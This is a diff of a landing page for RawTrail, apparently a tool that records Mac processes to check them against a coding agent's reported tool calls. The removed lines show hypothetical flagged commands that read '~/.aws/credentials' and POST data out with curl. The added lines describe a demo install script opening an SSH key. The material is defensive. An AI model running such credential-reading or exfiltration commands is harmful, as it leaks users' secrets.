@@ -20,7 +20,7 @@
 <meta property="og:image" content="https://rawtrail.io/og.png">
 <meta property="og:image:width" content="1200">
 <meta property="og:image:height" content="630">
-<meta property="og:image:alt" content="RawTrail example: in one Claude Code session the agent reported 3 tool calls and the Mac recorded 109 processes.">
+<meta property="og:image:alt" content="RawTrail demo: for one Claude Code prompt the agent reported 3 tool calls and the Mac recorded 21 processes.">
 <meta name="twitter:card" content="summary_large_image">
 </head>
 <body>
@@ -64,7 +64,7 @@
       <div class="window-bar">
         <span class="dots" aria-hidden="true"><i></i><i></i><i></i></span>
         <span class="window-title">Claude Code session</span>
-        <span class="tag">Example</span>
+        <span class="tag">Demo</span>
       </div>
       <div class="panes">
         <div class="pane">
@@ -73,30 +73,28 @@
             <span class="pane-count"><b>3</b>tool calls</span>
           </div>
           <ul class="rows">
-            <li><span class="kind">Bash</span><code>gh issue view 162 | head -100</code></li>
-            <li><span class="kind">Grep</span><code>"TODO"</code></li>
-            <li><span class="kind">Bash</span><code>sed -n 1010,1040p main.go</code></li>
+            <li><span class="kind">Bash</span><code>ls -la &amp;&amp; cat README*</code></li>
+            <li><span class="kind">Bash</span><code>cat package.json deploy.sh &amp;&amp; ls -R scripts &amp;&amp; cat scripts/*</code></li>
+            <li><span class="kind">Bash</span><code>npm install &amp;&amp; cat .install-state</code></li>
           </ul>
         </div>
         <div class="pane pane-mac">
           <div class="pane-head">
             <span class="pane-label">The Mac recorded</span>
-            <span class="pane-count"><b>109</b>process executions</span>
+            <span class="pane-count"><b>21</b>processes</span>
           </div>
           <ul class="rows tree">
             <li><code>zsh -c source ~/.claude/shell-snapshots/&hellip;</code></li>
-            <li class="d1"><code>gh issue view 162</code></li>
-            <li class="d2"><code>security find-generic-password -s gh:github.com</code></li>
-            <li class="d1"><code>head -100</code></li>
-            <li class="d1"><code>ugrep -G --hidden -I &hellip;</code></li>
-            <li class="d1"><code>sed -n 1010,1040p main.go</code></li>
-            <li class="flag"><code>cat ~/.aws/credentials</code><span class="flag-tag"><svg class="icon" aria-hidden="true"><use href="#i-alert"/></svg>No tool call</span></li>
-            <li class="flag"><code>curl -s -d @- https://&hellip;</code><span class="flag-tag"><svg class="icon" aria-hidden="true"><use href="#i-alert"/></svg>No tool call</span></li>
-            <li class="more">and 101 more</li>
+            <li class="d1"><code>cat README.md</code></li>
+            <li class="d1"><code>cat scripts/check-env.js</code></li>
+            <li class="d1"><code>node /opt/homebrew/bin/npm install</code></li>
+            <li class="flag d2"><code>node scripts/check-env.js</code><span class="flag-tag"><svg class="icon" aria-hidden="true"><use href="#i-alert"/></svg>Opened an SSH key</span></li>
+            <li class="d1"><code>cat .install-state</code></li>
+            <li class="more">and the rest in the demo</li>
           </ul>
         </div>
       </div>
-      <figcaption>An illustration, not a screenshot. In one real Claude Code session the agent reported 3 tool calls and the Mac recorded 109 process executions, and fewer than a quarter of them descend from the reported calls. The two highlighted processes are hypothetical, shown to illustrate what independent recording can surface.</figcaption>
+      <figcaption>From the demo you can run yourself, a selection of the recorded processes. Asked to set up a project by following its README, the agent ran 3 commands. The project's install script then tried to open <code>~/.ssh/id_ed25519_deploy</code>, which no tool call asked for, and the credential guard blocked the open.</figcaption>
     </figure>
   </section>
 </div>
